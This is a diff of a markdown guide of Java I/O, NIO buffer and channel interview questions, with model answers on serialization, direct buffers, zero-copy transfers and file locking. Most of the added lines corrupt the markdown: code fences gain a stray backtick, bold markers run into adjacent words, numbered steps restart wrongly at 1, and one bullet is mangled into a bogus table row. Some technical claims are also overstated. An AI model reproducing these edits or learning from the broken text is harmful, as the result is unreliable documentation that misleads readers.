@@ -1,4 +1,5 @@
-[🏠 Back to Home](README.md) | [📘 Back to Java I/O Guide](java_io.md)
+| [🏠 Back to Home](README.md) | [📘 Back to Java I/O Guide](java_io.md) |
+| ---------------------------- | --------------------------------------- |
 
 # 📘 Java I/O, NIO & High-Performance Channels: 200 Real-World Interview Scenarios Master Guide
 
@@ -51,7 +52,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** OS kernel context switches, user-space vs kernel-space transitions, disk sector reads, and internal buffer mechanics.
 - **Standout Technical Answer:**
   - **Raw `FileInputStream.read()`:**
-    - Each call to read a single byte triggers a **Native JNI Call** and an **OS Kernel System Call (`read()` syscall)**!
+    - Each call to read a single byte triggers a **Native JNI Call**and an**OS Kernel System Call (`read()` syscall)**!
     - Reading a 10MB file byte-by-byte causes **10,485,760 User-to-Kernel context switches**!
     - The CPU burns 99% of its cycles swapping register sets and saving thread state between ring 3 (user space) and ring 0 (kernel space).
   - **`BufferedInputStream`:**
@@ -118,7 +119,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Serialization metadata filtering, field reflection, and securing sensitive data.
 - **Standout Technical Answer:**
   - Marking a field `transient` instructs the JVM serialization mechanism:
-    ```java
+    ```java`
     private transient String creditCardPin;
     ```
     1. The field is completely omitted from the serialized byte representation.
@@ -136,7 +137,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Encrypted serialization, deep customization, and defending invariants during deserialization.
 - **Standout Technical Answer:**
   - Classes can define private hook methods with exact signatures:
-    ```java
+    ```java`
     private void writeObject(ObjectOutputStream out) throws IOException {
         out.defaultWriteObject(); // Serializes non-transient fields normally
         out.writeInt(encrypt(this.secretPin)); // Encrypt and write custom field
@@ -160,13 +161,13 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q8: What is `java.io.Externalizable`, and how does it differ from `Serializable`?
 - **What the Interviewer Evaluates:** Complete serialization control, performance trade-offs, and constructor requirements.
 - **Standout Technical Answer:**
-  | Feature | `Serializable` | `Externalizable` |
-  | :--- | :--- | :--- |
-  | **Mechanism** | Automatic JVM reflection | Completely manual code |
-  | **Methods** | Zero (Marker Interface) | `writeExternal(out)`, `readExternal(in)` |
-  | **Constructor** | No constructor invoked | **Requires `public no-arg constructor`** |
-  | **Performance** | Slower (reflection overhead) | Fastest (direct field writing) |
-  | **Payload Size** | Bloated (class metadata included) | Tiny (only raw data written) |
+| Feature          | `Serializable`                    | `Externalizable`                         |
+| :--------------- | :-------------------------------- | :--------------------------------------- |
+| **Mechanism**    | Automatic JVM reflection          | Completely manual code                   |
+| **Methods**      | Zero (Marker Interface)           | `writeExternal(out)`, `readExternal(in)` |
+| **Constructor**| No constructor invoked            |**Requires `public no-arg constructor`** |
+| **Performance**  | Slower (reflection overhead)      | Fastest (direct field writing)           |
+| **Payload Size** | Bloated (class metadata included) | Tiny (only raw data written)             |
   - In `Externalizable`, the developer is responsible for manually writing and reading every single field in exact lockstep order.
 - **Follow-Up Trap:** *"What happens if an `Externalizable` class lacks a `public` no-arg constructor?"*
   - *Winning Answer:* "Deserialization throws `InvalidClassException: no valid constructor` at runtime!"
@@ -185,7 +186,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
       - `GZIPInputStream`: Adds on-the-fly decompression.
       - `DataInputStream`: Adds primitive decoding (`readInt()`, `readLong()`).
   - **Dynamic Composition:**
-    ```java
+    ```java`
     InputStream pipeline = new DataInputStream(
         new BufferedInputStream(
             new GZIPInputStream(
@@ -204,7 +205,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Stream flushing, wrapper delegation, and preventing resource leaks.
 - **Standout Technical Answer:**
   - **ALWAYS CLOSE THE OUTERMOST WRAPPER STREAM!**
-  ```java
+  ```java`
   try (OutputStream out = new BufferedOutputStream(new FileOutputStream("file.txt"))) {
       out.write(data);
   } // Closes BufferedOutputStream!
@@ -222,7 +223,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Interface evolution, exception contracts, and Try-With-Resources compatibility.
 - **Standout Technical Answer:**
   - **`Closeable` (Java 5):**
-    ```java
+    ```java`
     public interface Closeable extends AutoCloseable {
         void close() throws IOException;
     }
@@ -231,7 +232,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Specifically declared `throws IOException`.
     - Strongly recommended to be **idempotent** (calling `close()` multiple times has no side effects).
   - **`AutoCloseable` (Java 7):**
-    ```java
+    ```java`
     public interface AutoCloseable {
         void close() throws Exception;
     }
@@ -289,7 +290,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **`PushbackInputStream` Architecture:**
     - Maintains an internal pushback buffer array: `protected byte[] buf`.
     - `unread(int b)` pushes the byte back into the buffer:
-      ```java
+      ```java`
       buf[--pos] = (byte) b;
       ```
     - When `read()` is called subsequently:
@@ -311,7 +312,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
       - `PrintStream` sets an internal boolean error flag: `trouble = true`.
       - Further write operations are silently ignored!
     - Developers must manually check:
-      ```java
+      ```java`
       if (System.out.checkError()) { /* Handle broken pipe */ }
       ```
   - **Production Rule:** Never use `System.out.println()` or `PrintStream` in server applications! Use SLF4J / Logback with proper async appenders.
@@ -324,7 +325,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Thread rendezvous, producer-consumer ring buffers, and thread association invariants.
 - **Standout Technical Answer:**
   - `PipedInputStream` and `PipedOutputStream` form an in-memory communications conduit between two threads:
-    ```java
+    ```java`
     PipedOutputStream out = new PipedOutputStream();
     PipedInputStream in = new PipedInputStream(out); // Connected pipe
     ```
@@ -345,7 +346,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Stream multiplexing, composite stream traversal, and lazy file chaining.
 - **Standout Technical Answer:**
   - `SequenceInputStream` provides a logical concatenation of two or more independent `InputStreams`:
-    ```java
+    ```java`
     Enumeration<InputStream> streamList = Collections.enumeration(List.of(stream1, stream2, stream3));
     SequenceInputStream combined = new SequenceInputStream(streamList);
     ```
@@ -367,7 +368,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - **Little-Endian:** Least Significant Byte (LSB) stored at lowest memory address (standard for x86 and ARM processors).
   - **`DataOutputStream` Enforcement:**
     - Regardless of the underlying CPU architecture (Intel x86 or Apple Silicon ARM), `DataOutputStream.writeInt(v)` **ALWAYS WRITES IN BIG-ENDIAN ORDER**:
-      ```java
+      ```java`
       out.write((v >>> 24) & 0xFF); // MSB first!
       out.write((v >>> 16) & 0xFF);
       out.write((v >>>  8) & 0xFF);
@@ -401,7 +402,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - **THE DATA HAS NOT BEEN WRITTEN TO PHYSICAL STORAGE!**
     - If the server suffers a sudden power cut 1 millisecond later, the data in the OS page cache is **permanently lost**!
   - **`FileDescriptor.sync()` (`fsync()` syscall):**
-    ```java
+    ```java`
     fileOutputStream.flush();
     fileOutputStream.getFD().sync(); // Invokes OS fsync()!
     ```
@@ -420,9 +421,9 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - Every `Buffer` (e.g., `ByteBuffer`, `IntBuffer`) is governed by 4 strict pointer invariants:
     $$\mathbf{0 \le \text{mark} \le \text{position} \le \text{limit} \le \text{capacity}}$$
-  1. **`capacity`:** The fixed total number of elements the buffer can hold. Allocated once and can **never be changed**.
+  1. **`capacity`:**The fixed total number of elements the buffer can hold. Allocated once and can**never be changed**.
   2. **`position`:** The index of the next element to be read or written. Automatically increments on `get()` / `put()`.
-  3. **`limit`:** The index of the first element that should **NOT** be read or written:
+  3. **`limit`:**The index of the first element that should**NOT** be read or written:
      - In **Writing Mode:** `limit == capacity` (you can write until the buffer is full).
      - In **Reading Mode:** `limit` marks the boundary of valid data written (you can only read up to `limit`).
   4. **`mark`:** A bookmarked index. Calling `mark()` sets `mark = position`. Calling `reset()` restores `position = mark`.
@@ -434,12 +435,12 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q22: Walk through the exact pointer changes during: `flip()`, `clear()`, `rewind()`, and `compact()`.
 - **What the Interviewer Evaluates:** State transitions between reading and writing, avoiding data corruption, and partial buffer drains.
 - **Standout Technical Answer:**
-  | Method | Action | New `limit` | New `position` | Mark Status |
-  | :--- | :--- | :--- | :--- | :--- |
-  | **`flip()`** | **Prepares Buffer for Reading** (Switches from write to read) | `limit = position` | `position = 0` | Cleared (`-1`) |
-  | **`clear()`** | **Prepares Buffer for Writing** (Does NOT erase data!) | `limit = capacity` | `position = 0` | Cleared (`-1`) |
-  | **`rewind()`** | **Re-Reads the Buffer** (Leaves limit unchanged) | Unchanged | `position = 0` | Cleared (`-1`) |
-  | **`compact()`** | **Copies Unread Bytes to Start** (Prepares for more writes) | `limit = capacity` | `position = remaining()` | Cleared (`-1`) |
+| Method          | Action                                                        | New `limit`        | New `position`           | Mark Status    |
+| :-------------- | :------------------------------------------------------------ | :----------------- | :----------------------- | :------------- |
+| **`flip()`**|**Prepares Buffer for Reading** (Switches from write to read) | `limit = position` | `position = 0`           | Cleared (`-1`) |
+| **`clear()`**|**Prepares Buffer for Writing** (Does NOT erase data!)        | `limit = capacity` | `position = 0`           | Cleared (`-1`) |
+| **`rewind()`**|**Re-Reads the Buffer** (Leaves limit unchanged)              | Unchanged          | `position = 0`           | Cleared (`-1`) |
+| **`compact()`**|**Copies Unread Bytes to Start** (Prepares for more writes)   | `limit = capacity` | `position = remaining()` | Cleared (`-1`) |
   - **`compact()` Deep Dive:**
     - If you read 3 out of 10 bytes, remaining 7 unread bytes are copied from index `3..9` to index `0..6` via `System.arraycopy()`.
     - Sets `position = 7` and `limit = capacity`.
@@ -463,7 +464,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **`DirectByteBuffer` (`ByteBuffer.allocateDirect(size)`):**
     - Allocated in **Native C-Heap Memory** outside the JVM heap using native `malloc()`.
     - Memory address is fixed and pinned in physical RAM.
-    - **Zero-Copy Native I/O:** The OS kernel reads/writes directly into the native buffer via **Direct Memory Access (DMA)** with **ZERO intermediate JVM copies**!
+    - **Zero-Copy Native I/O:**The OS kernel reads/writes directly into the native buffer via**Direct Memory Access (DMA)**with**ZERO intermediate JVM copies**!
 - **Follow-Up Trap:** *"Why shouldn't you use `allocateDirect()` for all buffers?"*
   - *Winning Answer:* "Because native memory allocation and deallocation via JNI/malloc are significantly slower than Eden heap allocation; direct buffers should be pooled and reused."
 
@@ -478,10 +479,10 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
        - A small **24-byte Java wrapper object** on the JVM Heap (`DirectByteBuffer`).
        - The actual $N$-byte block in native memory via `Unsafe.allocateMemory(size)`.
     2. Attached to the Java wrapper is a **`Cleaner`** (which extends `PhantomReference`):
-       ```java
+       ```java`
        cleaner = Cleaner.create(this, new Deallocator(base, size, cap));
        ```
-    3. When the tiny Java wrapper object on the heap becomes unreachable and is collected during a GC cycle:
+    1. When the tiny Java wrapper object on the heap becomes unreachable and is collected during a GC cycle:
        - The JVM enqueues the `PhantomReference`.
        - The ReferenceHandler daemon thread wakes up and executes `Deallocator.run()`, which invokes `Unsafe.freeMemory(address)` to free the native memory!
 - **Follow-Up Trap:** *"What happens if you allocate 10GB of direct buffers while your JVM heap is only 512MB and has plenty of free space?"*
@@ -495,7 +496,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - By default, Java does not expose a public `free()` method on `ByteBuffer`.
   - In high-throughput systems (like Netty or Lucene), relying on GC to free native memory causes catastrophic native memory exhaustion.
   - **The Explicit Cleaner Hack (Internal Unsafe Access):**
-    ```java
+    ```java`
     public static void destroyDirectBuffer(ByteBuffer buffer) {
         if (buffer.isDirect()) {
             try {
@@ -526,7 +527,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - If not explicitly configured, the direct memory limit defaults to **`-Xmx` (Maximum Heap Size)**!
     - If `-Xmx4g` is set, the application can allocate up to **4GB of Heap + 4GB of Direct Memory = 8GB total RAM**!
   - **Tuning JVM Flag:**
-    ```bash
+    ```bash`
     -XX:MaxDirectMemorySize=2g
     ```
     - Caps direct memory allocation at 2GB.
@@ -539,7 +540,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q27: How does `ByteBuffer.slice()` differ from `ByteBuffer.duplicate()`?
 - **What the Interviewer Evaluates:** Buffer views, shared backing storage, independent pointer coordinates, and zero-allocation sub-arrays.
 - **Standout Technical Answer:**
-  - Both methods create a **new view** sharing the exact same underlying memory backing (heap array or direct address), but with **independent pointer coordinates (`position`, `limit`, `mark`)**.
+  - Both methods create a **new view**sharing the exact same underlying memory backing (heap array or direct address), but with**independent pointer coordinates (`position`, `limit`, `mark`)**.
   - **`duplicate()` (Full Clone):**
     - Creates a new buffer whose `capacity`, `limit`, and `position` match the original buffer.
     - Changes to the data elements in either buffer are visible to both.
@@ -560,7 +561,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Defensive immutability, zero-copy read access, and `ReadOnlyBufferException`.
 - **Standout Technical Answer:**
   - Calling `buffer.asReadOnlyBuffer()`:
-    ```java
+    ```java`
     ByteBuffer readOnly = originalBuffer.asReadOnlyBuffer();
     ```
     - Returns a new `ByteBuffer` instance sharing the same data.
@@ -577,7 +578,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - Primitives occupy multiple bytes: `short` (2B), `int` (4B), `long` (8B).
   - **The Alignment Trap:**
-    - On modern CPUs (x86/ARM), reading an 8-byte `long` at an address that is **NOT a multiple of 8** is an **Unaligned Memory Access**:
+    - On modern CPUs (x86/ARM), reading an 8-byte `long` at an address that is **NOT a multiple of 8**is an**Unaligned Memory Access**:
       - On x86: The CPU hardware handles unaligned reads, but incurs a **2x to 3x clock cycle latency penalty**!
       - On older RISC architectures: Unaligned reads throw a hardware bus error!
   - **Buffer Underflow Trap:**
@@ -595,7 +596,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Calling `ByteBuffer.wrap(myArray)`:
     - **DOES NOT COPY A SINGLE BYTE!**
     - Returns a `HeapByteBuffer` that wraps the existing `myArray` reference directly:
-      ```java
+      ```java`
       this.hb = myArray;
       ```
     - `position = 0`, `limit = myArray.length`, `capacity = myArray.length`.
@@ -614,10 +615,10 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Reads bytes from a single channel into an **array of buffers in sequence**:
       - Fills Buffer 0 completely until its `limit`.
       - Then fills Buffer 1, Buffer 2, etc.
-    - **Use Case:** Splitting a network packet into fixed-size Header Buffer (16B) and dynamic Body Buffer (1024B) in a **single syscall**!
+    - **Use Case:**Splitting a network packet into fixed-size Header Buffer (16B) and dynamic Body Buffer (1024B) in a**single syscall**!
   - **Gathering Write (`GatheringByteChannel.write(ByteBuffer[] srcs)`):**
     - Writes bytes to a single channel from an **array of buffers in sequence**.
-    - **Use Case:** Assembling a message where Header, Payload, and Checksum reside in separate memory buffers, transmitting them in a **single OS network syscall (`writev`)** without concatenating them into a large contiguous array!
+    - **Use Case:**Assembling a message where Header, Payload, and Checksum reside in separate memory buffers, transmitting them in a**single OS network syscall (`writev`)** without concatenating them into a large contiguous array!
 - **Follow-Up Trap:** *"What is the underlying Linux system call for scattering/gathering I/O?"*
   - *Winning Answer:* "`readv()` and `writev()`."
 
@@ -641,7 +642,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - Default byte order in Java NIO buffers is **`ByteOrder.BIG_ENDIAN`**.
   - When interacting with binary files generated by C/C++ on x86 hardware or disk structures:
-    ```java
+    ```java`
     buffer.order(ByteOrder.LITTLE_ENDIAN);
     buffer.putInt(0x12345678);
     ```
@@ -663,7 +664,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - **Each iteration copies 65,535 bytes of memory**!
     - For a 1MB payload, it copies gigabytes of memory back and forth inside the L1/L2 CPU caches!
     - Throughput collapses due to **Memory Bus Saturation**.
-  - **The Solution:** Use a **Circular Ring Buffer** or Netty's `ByteBuf` (which uses dual read/write indices, eliminating memory copies completely).
+  - **The Solution:**Use a**Circular Ring Buffer** or Netty's `ByteBuf` (which uses dual read/write indices, eliminating memory copies completely).
 - **Follow-Up Trap:** *"Why doesn't JDK `ByteBuffer` have separate read and write indices like Netty?"*
   - *Winning Answer:* "JDK NIO was designed in 2002 (Java 1.4) around the single position/limit pointer state machine; Netty modernized this in 2012 by introducing independent readerIndex and writerIndex."
 
@@ -690,7 +691,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Type-specific views, byte-to-primitive index scaling, and pointer independence.
 - **Standout Technical Answer:**
   - Calling `buffer.asIntBuffer()` creates an `IntBuffer` view over the underlying byte buffer:
-    ```java
+    ```java`
     ByteBuffer bb = ByteBuffer.allocate(16); // 16 bytes
     IntBuffer ib = bb.asIntBuffer();         // 4 integers
     ```
@@ -698,7 +699,8 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - `ib.capacity() == 4` ($16 / 4 = 4$).
     - `ib.position(1)` advances by **4 bytes** in the underlying `ByteBuffer`!
     - Writing `ib.put(0, 42)` writes 4 bytes into indices 0, 1, 2, and 3 of the `ByteBuffer`.
-  - Eliminates manual bitwise shifting (`<< 24 | << 16`) when processing structured primitive arrays.
+| - Eliminates manual bitwise shifting (`<< 24` | << 16`) when processing structured primitive arrays.` |
+| --------------------------------------------- | ----------------------------------------------------- |
 - **Follow-Up Trap:** *"What happens if the underlying ByteBuffer has 15 bytes?"*
   - *Winning Answer:* "The last 3 bytes are truncated and inaccessible via the `IntBuffer` view because they cannot form a complete 4-byte integer."
 
@@ -708,7 +710,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** JDK NIO architectural shortcomings, Netty engineering innovations, and high-performance network design.
 - **Standout Technical Answer:**
   - Netty engineered `ByteBuf` to solve 5 fundamental flaws in JDK `ByteBuffer`:
-    1. **Dual Pointers:** Uses independent **`readerIndex`** and **`writerIndex`**. Eliminates the need to constantly call `flip()`, `clear()`, and `rewind()`!
+    1. **Dual Pointers:**Uses independent**`readerIndex`**and**`writerIndex`**. Eliminates the need to constantly call `flip()`, `clear()`, and `rewind()`!
     2. **Dynamic Capacity:** Expands automatically on demand like `StringBuilder`.
     3. **Pooling (jemalloc):** Integrates `PooledByteBufAllocator`, recycling off-heap memory via thread-local slab caches with sub-microsecond allocation.
     4. **Reference Counting:** Implements `ReferenceCounted` (`retain()`, `release()`) for deterministic native memory deallocation without waiting for GC Cleaners.
@@ -727,7 +729,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - `ByteBuffer.allocateDirect(10).hasArray() == false` (Direct buffers have no heap array!)
     - `readOnlyBuffer.hasArray() == false` (Read-only heap buffers hide their array to prevent mutation!)
   - **Defensive Coding Rule:**
-    ```java
+    ```java`
     if (buffer.hasArray()) {
         byte[] arr = buffer.array();
         int offset = buffer.arrayOffset() + buffer.position();
@@ -750,7 +752,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **The Architectural Rationale:**
     - Buffers were designed for ultra-high-speed I/O loops.
     - Adding `synchronized` or volatile writes would penalize single-threaded network loops with tens of millions of unnecessary lock acquisitions per second.
-  - **Production Rule:** Buffers must be strictly **thread-confined** (owned by a single thread at a time) or duplicated (`buffer.duplicate()`) so each thread has its own pointers.
+  - **Production Rule:**Buffers must be strictly**thread-confined** (owned by a single thread at a time) or duplicated (`buffer.duplicate()`) so each thread has its own pointers.
 - **Follow-Up Trap:** *"What happens if two threads concurrently execute `buffer.put(b)`?"*
   - *Winning Answer:* "Data corruption and `BufferOverflowException`! Both threads read the same `position`, overwrite each other's data, and increment the pointer unpredictably."
 
@@ -760,17 +762,17 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Bleeding-edge JDK modernization, Project Panama, `MemorySegment`, and deterministic safety.
 - **Standout Technical Answer:**
   - Java 22 standardized the **Foreign Function & Memory API (JEP 454)**:
-    - Deprecates old `Unsafe` off-heap allocation and replaces `ByteBuffer` with **`MemorySegment`** and **`Arena`**.
+    - Deprecates old `Unsafe` off-heap allocation and replaces `ByteBuffer` with **`MemorySegment`**and**`Arena`**.
   - **Core Advantages over `ByteBuffer`:**
     1. **64-bit Addressing:** `MemorySegment` supports $> 2\text{GB}$ buffers natively using `long` indices (JDK `ByteBuffer` was trapped in 32-bit `int` limits!).
     2. **Deterministic Lifetime Management:**
-       ```java
+       ```java`
        try (Arena arena = Arena.ofConfined()) {
            MemorySegment segment = arena.allocate(100_000_000); // 100MB
            segment.set(ValueLayout.JAVA_INT, 0, 42);
        } // EXITS BLOCK: Native memory deallocated INSTANTANEOUSLY with ZERO GC involvement!
        ```
-    3. **Spatial & Temporal Safety:** Accessing memory after the `Arena` closes throws `IllegalStateException` immediately, **eliminating C-style Use-After-Free crashes and SIGSEGV process deaths**!
+    1. **Spatial & Temporal Safety:**Accessing memory after the `Arena` closes throws `IllegalStateException` immediately,**eliminating C-style Use-After-Free crashes and SIGSEGV process deaths**!
 - **Follow-Up Trap:** *"Can you convert a `MemorySegment` to a `ByteBuffer`?"*
   - *Winning Answer:* "Yes: `segment.asByteBuffer()` provides seamless backward compatibility with existing NIO channel APIs."
 
@@ -781,13 +783,13 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q41: How does a `Channel` differ fundamentally from a traditional `Stream`?
 - **What the Interviewer Evaluates:** Unidirectional vs bidirectional data conduits, asynchronous capabilities, and direct buffer coupling.
 - **Standout Technical Answer:**
-  | Feature | Traditional `Stream` | NIO `Channel` |
-  | :--- | :--- | :--- |
-  | **Directionality** | **Unidirectional** (Needs separate `InputStream` & `OutputStream`) | **Bidirectional** (Read and write over the SAME channel instance) |
-  | **Data Unit** | Reads/writes raw bytes or chars directly | Reads/writes strictly through **`ByteBuffer`** objects |
-  | **Blocking Mode** | Always **Synchronous Blocking** | Can be **Non-Blocking** (via `SelectableChannel`) |
-  | **OS Integration** | Heavy JNI memory copies | Direct coupling to native OS file descriptors, sockets, & DMA |
-  | **Zero-Copy** | Impossible (requires user-space buffer) | Natively supported via `transferTo()` and `transferFrom()` |
+| Feature            | Traditional `Stream`                                              | NIO `Channel`                                                     |
+| :----------------- | :---------------------------------------------------------------- | :---------------------------------------------------------------- |
+| **Directionality**|**Unidirectional**(Needs separate `InputStream` & `OutputStream`) | **Bidirectional** (Read and write over the SAME channel instance) |
+| **Data Unit**      | Reads/writes raw bytes or chars directly                          | Reads/writes strictly through**`ByteBuffer`** objects             |
+| **Blocking Mode**  | Always**Synchronous Blocking**                                    | Can be**Non-Blocking** (via `SelectableChannel`)                  |
+| **OS Integration** | Heavy JNI memory copies                                           | Direct coupling to native OS file descriptors, sockets, & DMA     |
+| **Zero-Copy**      | Impossible (requires user-space buffer)                           | Natively supported via `transferTo()` and `transferFrom()`        |
   - A Channel is essentially an open portal to a native OS resource (file, TCP socket, pipe) through which buffers are exchanged.
 - **Follow-Up Trap:** *"Can a `FileChannel` be configured as non-blocking?"*
   - *Winning Answer:* "NO! `FileChannel` does NOT extend `SelectableChannel` and cannot be registered with a `Selector`; file operations in the OS kernel are inherently blocking or require asynchronous POSIX AIO."
@@ -804,13 +806,13 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     4. OS Socket Buffer $\to$ Network Interface Card (NIC) Buffer (DMA Copy).
     - **Total:** 4 context switches, 2 CPU memory copies, 2 DMA transfers.
   - **Zero-Copy with `FileChannel.transferTo()` (0 CPU Copies, 2 Context Switches):**
-    ```java
+    ```java`
     fileChannel.transferTo(position, count, socketChannel);
     ```
     1. Direct JNI invocation triggers the **Linux `sendfile()` system call**.
     2. Data moves: **Disk $\to$ OS Page Cache (via DMA)**.
     3. With modern NIC Scatter-Gather DMA: the kernel writes tiny descriptor headers to the socket buffer, and **the NIC reads directly from the OS Page Cache via DMA**!
-    4. **Zero CPU memory copies** and **Zero bytes copied into JVM user space**!
+    4. **Zero CPU memory copies**and**Zero bytes copied into JVM user space**!
   - Throughput reaches full hardware wire-speed ($10\text{--}40\text{ Gbps}$) with near-zero CPU utilization.
 - **Follow-Up Trap:** *"Why can't you use `transferTo()` to send encrypted TLS/SSL data directly to a socket?"*
   - *Winning Answer:* "Because TLS encryption requires CPU cycles to encrypt raw bytes in user-space memory before transmitting; zero-copy bypasses user-space entirely, making in-flight CPU encryption impossible without hardware-offloaded TLS NICs."
@@ -824,12 +826,12 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **The Kafka Secret Sauce:**
     1. **Zero JVM Memory Bloat:** Kafka does NOT cache messages in JVM heap memory (avoiding GC pauses and 24-byte object wrappers).
     2. **OS Page Cache Mastery:** When consumers read messages, Kafka invokes:
-       ```java
+       ```java`
        fileChannel.transferTo(offset, messageSize, socketChannel);
        ```
-    3. Because producers recently wrote those messages, they are **already resident in the Linux OS Page Cache**!
-    4. The OS streams messages straight from the OS Page Cache to the NIC buffer with zero disk reads and zero JVM copies!
-    5. Allows a single Kafka broker to saturate 10Gbps network interfaces with less than 20% CPU utilization.
+    1. Because producers recently wrote those messages, they are **already resident in the Linux OS Page Cache**!
+    2. The OS streams messages straight from the OS Page Cache to the NIC buffer with zero disk reads and zero JVM copies!
+    3. Allows a single Kafka broker to saturate 10Gbps network interfaces with less than 20% CPU utilization.
 - **Follow-Up Trap:** *"What happens when Kafka consumers lag behind by hours?"*
   - *Winning Answer:* "The OS Page Cache misses, forcing physical disk reads from NVMe storage; however, because reads remain sequential, NVMe sequential read bandwidth is fully maximized."
 
@@ -843,7 +845,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Flushes **FILE CONTENT (DATA BYTES) ONLY**!
     - Skips updating file metadata (access time, inode modification time).
     - Eliminates a second seek/write to the filesystem inode table!
-    - **Significant Performance Booster:** Boosts database append-log throughput by **$20\%\text{--}40\%$**.
+    - **Significant Performance Booster:**Boosts database append-log throughput by**$20\%\text{--}40\%$**.
   - **`force(true)` (Maps to `fsync()` syscall):**
     - Flushes **FILE CONTENT AND ALL METADATA** (file size, timestamp, ownership, permissions).
     - Requires writing both the data blocks and the filesystem inode metadata blocks to disk.
@@ -865,7 +867,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Prevents any process from acquiring an exclusive lock.
     - Ideal for concurrent read-only queries (readers-writer lock pattern).
   - **Non-Blocking Lock:**
-    ```java
+    ```java`
     FileLock lock = channel.tryLock(); // Returns null immediately if lock held by another process!
     ```
 - **Follow-Up Trap:** *"Can two threads within the SAME JVM process acquire conflicting FileLocks on the same channel?"*
@@ -879,7 +881,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **Advisory Locking (Standard Linux / Unix):**
     - The OS kernel maintains lock records, but **DOES NOT ENFORCE THEM AT THE HARDWARE READ/WRITE LEVEL**!
     - A cooperative process that calls `channel.lock()` will wait.
-    - **The Hazard:** A rogue process (or C script) can open the file and execute `write()` directly, **bypassing the lock entirely and corrupting the file**!
+    - **The Hazard:**A rogue process (or C script) can open the file and execute `write()` directly,**bypassing the lock entirely and corrupting the file**!
   - **Mandatory Locking (Windows):**
     - Enforced directly by the Windows OS kernel (`LockFileEx`).
     - If Process A holds an exclusive lock, any read or write attempt by Process B is **strictly blocked or denied by the OS with Access Denied**, regardless of whether Process B checked for locks!
@@ -899,7 +901,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
       - Thread 2 reads at pos 1024 $\to$ pos becomes 2048.
       - Concurrent threads interleave reads unpredictably!
   - **The Solution: Position-Independent I/O (`pread` / `pwrite`):**
-    ```java
+    ```java`
     channel.read(dst, fileOffset);  // Thread-Safe! Does NOT use or update channel position!
     channel.write(src, fileOffset); // Thread-Safe! Directly invokes pread/pwrite syscalls!
     ```
@@ -913,14 +915,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** OS atomic append flags, `O_APPEND` syscall behavior, and avoiding `position(size())` race bugs.
 - **Standout Technical Answer:**
   - **The Broken Idiom (Race Condition Bug):**
-    ```java
+    ```java`
     // DANGEROUS! Broken under multi-process concurrency:
     channel.position(channel.size());
     channel.write(buffer);
     ```
     - Another process can append data between `channel.size()` and `channel.write()`, causing data overwrites!
   - **The Atomically Safe Idiom:**
-    ```java
+    ```java`
     FileChannel channel = FileChannel.open(path, 
         StandardOpenOption.WRITE, 
         StandardOpenOption.CREATE, 
@@ -942,7 +944,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Although `transferTo(position, count, target)` takes a `long count`, **the underlying OS kernel syscall (`sendfile` on Linux) caps individual transfers at $2\text{ GB} - 1\text{ byte}$ ($2,147,483,647\text{ bytes}$)**!
   - In addition, network congestion or full socket buffers can cause `transferTo()` to return a **partial transfer** (transferring fewer bytes than requested).
   - **Production-Grade Robust Transfer Loop:**
-    ```java
+    ```java`
     public static void transferFully(FileChannel src, long position, long totalBytes, WritableByteChannel dest) throws IOException {
         long transferred = 0;
         while (transferred < totalBytes) {
@@ -999,7 +1001,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - When Thread A is blocked inside an I/O operation on an interruptible channel (e.g., `channel.read()` or `channel.write()`):
   - If Thread B calls:
-    ```java
+    ```java`
     channel.close();
     ```
   - **The Exception Chain:**
